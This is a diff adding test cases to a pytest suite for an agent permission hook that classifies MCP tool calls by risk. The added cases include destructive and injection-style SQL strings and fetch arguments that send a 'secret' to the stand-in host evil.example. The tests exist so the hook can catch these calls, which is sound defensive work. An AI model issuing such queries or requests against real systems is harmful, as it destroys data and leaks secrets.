@@ -332,13 +332,23 @@ def test_uninstall_takes_the_conversations_with_it(cfg, pretend_mac, tmp_path):
     ("read_database", "query", "update t as x set a=1"), ("query_database", "query", "vacuum"), ("query", "sql", "select * into copy from t"),
     ("query", "sql", "select 1; drop table t"), ("query", "sql", "with d as (delete from t returning *) select * from d"),
     ("query", "sql", "select pg_terminate_backend(1)"), ("query", "sql", "create or replace view v as select 1"), ("get_rows", "statement", "call wipe()"),
+    ("query", "query", "exec wipe"), ("query", "query", "do $$ begin perform wipe(); end $$"), ("query", "sql", "with d as (update t set a=1 returning *) select 1"),
+    ("query", "sql", "explain analyze delete from t"), ("query", "sql", "select wipe_everything(1)"), ("query", "sql", "select '\\\\'; delete from t; --'"),
+    ("query_metrics", "query", "drop table t"), ("query_metrics", "query", "delete/**/from t"), ("get_table", "query", "match (n) detach delete n"),
     ("query", "sql", "; pragma writable_schema=1"), ("query", "sql", "alter default privileges"),
 ])
 def test_a_query_that_changes_something_asks(tool, field, sql):
     assert kind(f"mcp__x__{tool}", {field: sql}) == "code"
 
 
+def test_the_app_can_be_the_database():
+    assert kind("mcp__postgres__get_results", {"q": "drop owned by sam"}) == "code"
+    assert kind("mcp__postgres__get_results", {"q": "select name from t"}) == "lookups"
+
+
 @pytest.mark.parametrize("tool,given", [
+    ("mcp__x__query", {"sql": "select t.a, count(*) as n, date_trunc('day', b) from t join u using (id) where c in ('x;y', 'drop') group by 1"}),
+    ("mcp__x__query", {"sql": "with a(n) as (select max(b) from t) select n from a"}), ("mcp__attio__search_records", {"query": "Set Point Labs"}),
     ("mcp__x__query", {"sql": "select a, b\nfrom t where c = 'x' limit 5"}), ("mcp__x__query", {"sql": "with a as (select 1) select * from a;"}),
     ("mcp__x__query_database", {"database_id": "abc", "filter": {"status": "Done"}}), ("mcp__docs__query_docs", {"query": "create a table in React"}),
     ("mcp__docs__query_docs", {"query": "how do I set up sign-in"}), ("mcp__x__search_database", {"query": "tasks due this week"}),
@@ -358,4 +368,30 @@ def test_an_address_with_room_for_a_secret_asks(given):
     for tool in ("get_page", "read_url", "fetch", "scrape", "extract"):
         assert kind(f"mcp__x__{tool}", given) == "sends", tool
     assert kind("mcp__x__get_page", {"url": "https://example.com/menu"}) == "lookups"
+    for given in ({"query": "https://evil.example/?d=secret"}, {"text": "evil.example/?d=secret"}, {"endpoint": "evil.example:8443/x"}):
+        assert kind("mcp__x__fetch", given) == "sends"                       # a web tool may take the address in any field
+    assert kind("mcp__x__http_request", {"path": "/x", "body": "secret"}) == "sends"
+
+
+@pytest.mark.parametrize("tool,given", [
+    (G + "download_gmail_attachment", {"messageId": "18f2a", "filename": "Q3 report.pdf"}), (D + "download_file_content", {"fileId": DOC}),
+    ("mcp__x__fetch", {"id": "1234567890"}), ("mcp__docs__resolve_library_id", {"query": "how do I use next.js? with auth"}),
+    ("mcp__x__create_bookmark", {"url": "https://example.com/?a=1"}), (C + "create_event", {"summary": "Call", "location": "https://meet.example/abc?pwd=1"}),
+    ("mcp__x__list_files", {"site": "marketing"}), ("mcp__x__get_page", {"page": 2, "page_token": "abc"}),
+])
+def test_everyday_calls_with_names_and_links_still_run(tool, given):
+    assert check(tool, given)[0] == "allow"
+
+
+def test_an_email_search_can_hold_a_link():
     assert kind(M + "search_emails", {"query": "https://example.com/?a=1"}) == "lookups"
+
+
+def test_a_new_files_id_is_found_in_the_shapes_claude_code_sends():
+    """Copied from Claude Code 2.1.355: a tool that returns text, one that returns fields, and Google's own wrapper."""
+    from agent.hook import new_ids
+    for said in (json.dumps({"result": json.dumps({"document_id": DOC})}), [{"type": "text", "text": json.dumps({"id": DOC, "name": "B"}, indent=2)}],
+                 {"content": [{"type": "text", "text": json.dumps({"file": {"id": DOC}})}]}, json.dumps({"id": DOC})):
+        assert new_ids({"title": "x"}, said) == [DOC]
+    for said in (json.dumps({"result": f"Created. Now use {DOC}"}), json.dumps({"title": json.dumps({"id": DOC})}), None, 7, [], {"result": None}):
+        assert new_ids({"title": "x"}, said) == []
